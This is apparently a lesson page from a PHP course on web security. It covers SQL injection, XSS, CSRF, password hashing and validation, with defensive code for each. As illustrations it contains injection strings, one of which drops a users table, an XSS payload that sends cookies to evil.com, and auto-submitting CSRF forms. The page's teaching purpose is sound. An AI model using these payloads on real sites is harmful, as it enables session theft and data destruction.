@@ -1,0 +1,448 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Module 7: Security Best Practices - PHP Excellence Course</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism-tomorrow.min.css" rel="stylesheet">
+    <link rel="stylesheet" href="../css/styles.css">
+</head>
+<body data-module="module-7">
+    <header class="header">
+        <div class="header-content">
+            <a href="../index.html" class="logo"><div class="logo-icon">PHP</div><span>PHP Excellence</span></a>
+            <nav class="header-nav">
+                <a href="../index.html" class="nav-link">Course</a>
+                <a href="../cheatsheets/security.html" class="nav-link">Cheatsheets</a>
+                <button class="theme-toggle" aria-label="Toggle theme">
+                    <svg class="sun-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="5"></circle><line x1="12" y1="1" x2="12" y2="3"></line><line x1="12" y1="21" x2="12" y2="23"></line><line x1="4.22" y1="4.22" x2="5.64" y2="5.64"></line><line x1="18.36" y1="18.36" x2="19.78" y2="19.78"></line><line x1="1" y1="12" x2="3" y2="12"></line><line x1="21" y1="12" x2="23" y2="12"></line><line x1="4.22" y1="19.78" x2="5.64" y2="18.36"></line><line x1="18.36" y1="5.64" x2="19.78" y2="4.22"></line></svg>
+                    <svg class="moon-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"></path></svg>
+                </button>
+            </nav>
+        </div>
+    </header>
+
+    <section class="module-header">
+        <div class="module-header-content">
+            <div class="breadcrumb"><a href="../index.html">Course</a><span>/</span><span>Module 7</span></div>
+            <h1>Security Best Practices</h1>
+            <div class="module-meta"><span>5 Lessons</span><span>Critical</span></div>
+        </div>
+    </section>
+
+    <div class="module-content">
+        <div class="learning-objectives">
+            <h3>Learning Objectives</h3>
+            <ul>
+                <li>Prevent SQL injection attacks</li>
+                <li>Protect against XSS (Cross-Site Scripting)</li>
+                <li>Implement CSRF protection</li>
+                <li>Hash passwords securely</li>
+                <li>Validate and sanitize input properly</li>
+            </ul>
+        </div>
+
+        <!-- Lesson 7.1 -->
+        <div class="lesson" id="lesson-1">
+            <div class="lesson-header">
+                <div class="lesson-checkbox" data-module="module-7" data-lesson="lesson-1"></div>
+                <h2>Lesson 7.1: SQL Injection Prevention</h2>
+            </div>
+            <div class="lesson-content">
+                <div class="info-box error">
+                    <div class="info-box-title">SQL Injection is #1 in OWASP Top 10</div>
+                    <p>SQL injection remains one of the most dangerous and common web vulnerabilities. It can lead to complete database compromise, data theft, and even server takeover.</p>
+                </div>
+
+                <h3>How SQL Injection Works</h3>
+                <div class="code-block">
+                    <div class="code-header"><span class="language">PHP</span></div>
+                    <pre class="language-php><code class="language-php">// Vulnerable code
+$email = $_POST['email'];  // User inputs: ' OR '1'='1
+$sql = "SELECT * FROM users WHERE email = '$email'";
+// Becomes: SELECT * FROM users WHERE email = '' OR '1'='1'
+// Returns ALL users!
+
+// Even worse - data deletion
+$id = $_GET['id'];  // User inputs: 1; DROP TABLE users;--
+$sql = "DELETE FROM orders WHERE id = $id";
+// Becomes: DELETE FROM orders WHERE id = 1; DROP TABLE users;--
+// Deletes entire users table!</code></pre>
+                </div>
+
+                <h3>The Only Defense: Prepared Statements</h3>
+                <div class="code-block">
+                    <div class="code-header"><span class="language">PHP</span></div>
+                    <pre class="language-php><code class="language-php">// SAFE: Positional parameters
+$stmt = $pdo->prepare('SELECT * FROM users WHERE email = ?');
+$stmt->execute([$email]);
+
+// SAFE: Named parameters
+$stmt = $pdo->prepare('SELECT * FROM users WHERE email = :email');
+$stmt->execute(['email' => $email]);
+
+// SAFE: For LIKE queries
+$search = '%' . $term . '%';
+$stmt = $pdo->prepare('SELECT * FROM products WHERE name LIKE ?');
+$stmt->execute([$search]);
+
+// SAFE: For ORDER BY (whitelist approach)
+$allowedColumns = ['name', 'price', 'created_at'];
+$orderBy = in_array($_GET['sort'], $allowedColumns) ? $_GET['sort'] : 'name';
+$stmt = $pdo->prepare("SELECT * FROM products ORDER BY $orderBy");
+$stmt->execute();</code></pre>
+                </div>
+
+                <div class="info-box warning">
+                    <div class="info-box-title">Identifiers Cannot Be Parameterized</div>
+                    <p>Table names, column names, and ORDER BY/LIMIT values cannot use prepared statement parameters. Use whitelist validation for these.</p>
+                </div>
+            </div>
+        </div>
+
+        <!-- Lesson 7.2 -->
+        <div class="lesson" id="lesson-2">
+            <div class="lesson-header">
+                <div class="lesson-checkbox" data-module="module-7" data-lesson="lesson-2"></div>
+                <h2>Lesson 7.2: XSS (Cross-Site Scripting) Prevention</h2>
+            </div>
+            <div class="lesson-content">
+                <p>XSS occurs when an attacker injects malicious scripts into pages viewed by other users. These scripts can steal cookies, session tokens, or perform actions as the victim.</p>
+
+                <h3>XSS Attack Example</h3>
+                <div class="code-block">
+                    <div class="code-header"><span class="language">PHP</span></div>
+                    <pre class="language-php><code class="language-php">// User submits this as their "name":
+// &lt;script&gt;document.location='http://evil.com/steal?cookie='+document.cookie&lt;/script&gt;
+
+// Vulnerable code - echoes without escaping
+&lt;h1&gt;Welcome, &lt;?= $user->name ?&gt;&lt;/h1&gt;
+
+// The script runs in every user's browser who views this page!
+// Their session cookies are sent to the attacker</code></pre>
+                </div>
+
+                <h3>The Defense: Always Escape Output</h3>
+                <div class="code-block">
+                    <div class="code-header"><span class="language">PHP</span></div>
+                    <pre class="language-php><code class="language-php">// SAFE: htmlspecialchars converts &lt; &gt; to &amp;lt; &amp;gt;
+&lt;h1&gt;Welcome, &lt;?= htmlspecialchars($user->name, ENT_QUOTES, 'UTF-8') ?&gt;&lt;/h1&gt;
+
+// Create a helper function
+function e(string $value): string {
+    return htmlspecialchars($value, ENT_QUOTES, 'UTF-8');
+}
+
+// Use in templates
+&lt;p&gt;&lt;?= e($user->bio) ?&gt;&lt;/p&gt;
+&lt;a href="/user/&lt;?= e($user->id) ?&gt;"&gt;&lt;?= e($user->name) ?&gt;&lt;/a&gt;
+
+// For URLs, use urlencode()
+&lt;a href="/search?q=&lt;?= urlencode($query) ?&gt;"&gt;Search&lt;/a&gt;
+
+// For JavaScript context, use json_encode()
+&lt;script&gt;
+    var userData = &lt;?= json_encode($user, JSON_HEX_TAG | JSON_HEX_APOS) ?&gt;;
+&lt;/script&gt;</code></pre>
+                </div>
+
+                <h3>Content Security Policy</h3>
+                <div class="code-block">
+                    <div class="code-header"><span class="language">PHP</span></div>
+                    <pre class="language-php><code class="language-php">// Add CSP header to prevent inline script execution
+header("Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline'");
+
+// This prevents injected scripts from running even if XSS exists</code></pre>
+                </div>
+            </div>
+        </div>
+
+        <!-- Lesson 7.3 -->
+        <div class="lesson" id="lesson-3">
+            <div class="lesson-header">
+                <div class="lesson-checkbox" data-module="module-7" data-lesson="lesson-3"></div>
+                <h2>Lesson 7.3: CSRF (Cross-Site Request Forgery) Prevention</h2>
+            </div>
+            <div class="lesson-content">
+                <p>CSRF tricks users into performing actions they didn't intend. An attacker creates a malicious page that submits a form to your site using the victim's session.</p>
+
+                <h3>CSRF Attack Example</h3>
+                <div class="code-block">
+                    <div class="code-header"><span class="language">HTML</span></div>
+                    <pre class="language-php><code class="language-html">&lt;!-- On attacker's website --&gt;
+&lt;img src="https://yourbank.com/transfer?to=attacker&amount=1000"&gt;
+
+&lt;!-- Or hidden form that auto-submits --&gt;
+&lt;form action="https://yoursite.com/delete-account" method="POST" id="evil"&gt;
+    &lt;input type="hidden" name="confirm" value="yes"&gt;
+&lt;/form&gt;
+&lt;script&gt;document.getElementById('evil').submit();&lt;/script&gt;
+
+&lt;!-- If user is logged in to yoursite.com, the action happens! --&gt;</code></pre>
+                </div>
+
+                <h3>CSRF Token Protection</h3>
+                <div class="code-block">
+                    <div class="code-header"><span class="language">PHP</span></div>
+                    <pre class="language-php><code class="language-php">&lt;?php
+class CsrfProtection {
+    public static function generateToken(): string {
+        if (empty($_SESSION['csrf_token'])) {
+            $_SESSION['csrf_token'] = bin2hex(random_bytes(32));
+        }
+        return $_SESSION['csrf_token'];
+    }
+
+    public static function validateToken(?string $token): bool {
+        if (empty($token) || empty($_SESSION['csrf_token'])) {
+            return false;
+        }
+        // Use hash_equals to prevent timing attacks
+        return hash_equals($_SESSION['csrf_token'], $token);
+    }
+
+    public static function getTokenField(): string {
+        return '&lt;input type="hidden" name="csrf_token" value="'
+             . self::generateToken() . '"&gt;';
+    }
+}
+
+// In your form
+&lt;form method="POST" action="/account/delete"&gt;
+    &lt;?= CsrfProtection::getTokenField() ?&gt;
+    &lt;button type="submit"&gt;Delete Account&lt;/button&gt;
+&lt;/form&gt;
+
+// In your controller
+public function delete(Request $request): Response {
+    if (!CsrfProtection::validateToken($request->post('csrf_token'))) {
+        return new Response('Invalid CSRF token', 403);
+    }
+
+    // Safe to proceed
+    $this->userService->deleteAccount($request->user());
+    return Response::redirect('/goodbye');
+}</code></pre>
+                </div>
+
+                <h3>SameSite Cookies</h3>
+                <div class="code-block">
+                    <div class="code-header"><span class="language">PHP</span></div>
+                    <pre class="language-php><code class="language-php">// Set session cookie with SameSite attribute
+session_set_cookie_params([
+    'lifetime' => 0,
+    'path' => '/',
+    'domain' => '',
+    'secure' => true,      // HTTPS only
+    'httponly' => true,    // No JavaScript access
+    'samesite' => 'Lax'    // Prevent CSRF
+]);</code></pre>
+                </div>
+            </div>
+        </div>
+
+        <!-- Lesson 7.4 -->
+        <div class="lesson" id="lesson-4">
+            <div class="lesson-header">
+                <div class="lesson-checkbox" data-module="module-7" data-lesson="lesson-4"></div>
+                <h2>Lesson 7.4: Password Hashing</h2>
+            </div>
+            <div class="lesson-content">
+                <div class="info-box error">
+                    <div class="info-box-title">NEVER Store Plain Text Passwords!</div>
+                    <p>If your database is breached, all user passwords are exposed. Always hash passwords using <code>password_hash()</code>.</p>
+                </div>
+
+                <div class="code-block">
+                    <div class="code-header"><span class="language">PHP</span></div>
+                    <pre class="language-php><code class="language-php">&lt;?php
+class User {
+    private string $passwordHash;
+
+    public function setPassword(string $plainPassword): void {
+        // Validate password strength first
+        if (strlen($plainPassword) &lt; 8) {
+            throw new InvalidArgumentException('Password must be at least 8 characters');
+        }
+
+        // Hash with bcrypt (automatically handles salt)
+        $this->passwordHash = password_hash($plainPassword, PASSWORD_DEFAULT);
+    }
+
+    public function verifyPassword(string $plainPassword): bool {
+        return password_verify($plainPassword, $this->passwordHash);
+    }
+
+    public function needsRehash(): bool {
+        // Check if hash needs upgrading (new PHP version, higher cost)
+        return password_needs_rehash($this->passwordHash, PASSWORD_DEFAULT);
+    }
+
+    public function getPasswordHash(): string {
+        return $this->passwordHash;
+    }
+}
+
+// Registration
+$user = new User();
+$user->setPassword($_POST['password']);
+$userRepo->save($user);
+
+// Login
+$user = $userRepo->findByEmail($_POST['email']);
+
+if (!$user || !$user->verifyPassword($_POST['password'])) {
+    // Don't reveal which part was wrong!
+    throw new AuthenticationException('Invalid email or password');
+}
+
+// Upgrade hash if needed (on successful login)
+if ($user->needsRehash()) {
+    $user->setPassword($_POST['password']);
+    $userRepo->save($user);
+}
+
+$_SESSION['user_id'] = $user->getId();</code></pre>
+                </div>
+
+                <div class="info-box tip">
+                    <div class="info-box-title">PASSWORD_DEFAULT is Recommended</div>
+                    <p><code>PASSWORD_DEFAULT</code> currently uses bcrypt but will automatically upgrade to stronger algorithms in future PHP versions. Your code stays secure without changes.</p>
+                </div>
+            </div>
+        </div>
+
+        <!-- Lesson 7.5 -->
+        <div class="lesson" id="lesson-5">
+            <div class="lesson-header">
+                <div class="lesson-checkbox" data-module="module-7" data-lesson="lesson-5"></div>
+                <h2>Lesson 7.5: Input Validation & Sanitization</h2>
+            </div>
+            <div class="lesson-content">
+                <p><strong>Validation</strong> checks if input meets requirements. <strong>Sanitization</strong> cleans input for safe use. Do both!</p>
+
+                <div class="code-block">
+                    <div class="code-header"><span class="language">PHP</span></div>
+                    <pre class="language-php><code class="language-php">&lt;?php
+class Validator {
+    private array $errors = [];
+
+    public function required(string $field, mixed $value): self {
+        if ($value === null || $value === '' || $value === []) {
+            $this->errors[$field] = "$field is required";
+        }
+        return $this;
+    }
+
+    public function email(string $field, mixed $value): self {
+        if (!empty($value) && !filter_var($value, FILTER_VALIDATE_EMAIL)) {
+            $this->errors[$field] = "$field must be a valid email address";
+        }
+        return $this;
+    }
+
+    public function minLength(string $field, mixed $value, int $min): self {
+        if (!empty($value) && strlen($value) < $min) {
+            $this->errors[$field] = "$field must be at least $min characters";
+        }
+        return $this;
+    }
+
+    public function maxLength(string $field, mixed $value, int $max): self {
+        if (!empty($value) && strlen($value) > $max) {
+            $this->errors[$field] = "$field must be at most $max characters";
+        }
+        return $this;
+    }
+
+    public function numeric(string $field, mixed $value): self {
+        if (!empty($value) && !is_numeric($value)) {
+            $this->errors[$field] = "$field must be a number";
+        }
+        return $this;
+    }
+
+    public function in(string $field, mixed $value, array $allowed): self {
+        if (!empty($value) && !in_array($value, $allowed, true)) {
+            $this->errors[$field] = "$field is not a valid option";
+        }
+        return $this;
+    }
+
+    public function isValid(): bool {
+        return empty($this->errors);
+    }
+
+    public function getErrors(): array {
+        return $this->errors;
+    }
+}
+
+// Usage
+$validator = new Validator();
+$validator
+    ->required('email', $request->post('email'))
+    ->email('email', $request->post('email'))
+    ->required('password', $request->post('password'))
+    ->minLength('password', $request->post('password'), 8)
+    ->required('role', $request->post('role'))
+    ->in('role', $request->post('role'), ['user', 'admin', 'moderator']);
+
+if (!$validator->isValid()) {
+    return Response::json(['errors' => $validator->getErrors()], 422);
+}
+
+// Filter functions for sanitization
+$email = filter_var($input, FILTER_SANITIZE_EMAIL);
+$int = filter_var($input, FILTER_VALIDATE_INT);
+$url = filter_var($input, FILTER_SANITIZE_URL);</code></pre>
+                </div>
+            </div>
+        </div>
+
+        <!-- Quiz -->
+        <div class="quiz-section">
+            <h3>Module 7 Quiz</h3>
+            <div class="quiz-question">
+                <p>What function should you use to hash passwords in PHP?</p>
+                <div class="quiz-options">
+                    <label class="quiz-option" data-correct="false"><input type="radio" name="q1"><span class="quiz-radio"></span><span>md5()</span></label>
+                    <label class="quiz-option" data-correct="false"><input type="radio" name="q1"><span class="quiz-radio"></span><span>sha256()</span></label>
+                    <label class="quiz-option" data-correct="true"><input type="radio" name="q1"><span class="quiz-radio"></span><span>password_hash()</span></label>
+                    <label class="quiz-option" data-correct="false"><input type="radio" name="q1"><span class="quiz-radio"></span><span>base64_encode()</span></label>
+                </div>
+                <div class="quiz-feedback" data-explanation="password_hash() with PASSWORD_DEFAULT uses bcrypt with automatic salting. md5() and sha256() are NOT suitable for passwords - they're too fast and don't salt."></div>
+                <button class="btn btn-primary btn-sm quiz-submit">Check Answer</button>
+            </div>
+        </div>
+
+        <div class="notes-section">
+            <h3><svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M11 4H4a2 2 0 0 0-2 2v14a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2v-7"></path><path d="M18.5 2.5a2.121 2.121 0 0 1 3 3L12 15l-4 1 1-4 9.5-9.5z"></path></svg>Your Notes</h3>
+            <textarea class="notes-textarea" data-module="module-7" placeholder="Take notes for this module..."></textarea>
+            <div class="notes-status"></div>
+        </div>
+
+        <div class="module-nav">
+            <a href="module-6.html" class="module-nav-link prev">
+                <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M19 12H5M12 19l-7-7 7-7"/></svg>
+                <div><div class="label">Previous</div><div class="title">Database Layer & PDO</div></div>
+            </a>
+            <a href="module-8.html" class="module-nav-link next">
+                <div><div class="label">Next Module</div><div class="title">PHPUnit Testing</div></div>
+                <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M5 12h14M12 5l7 7-7 7"/></svg>
+            </a>
+        </div>
+    </div>
+
+    <footer class="footer"><div class="footer-content"><p style="color: var(--text-muted);">PHP Excellence Learning Course</p></div></footer>
+
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/components/prism-php.min.js"></script>
+    <script src="../js/app.js"></script>
+    <script src="../js/progress.js"></script>
+    <script src="../js/notes.js"></script>
+</body>
+</html>
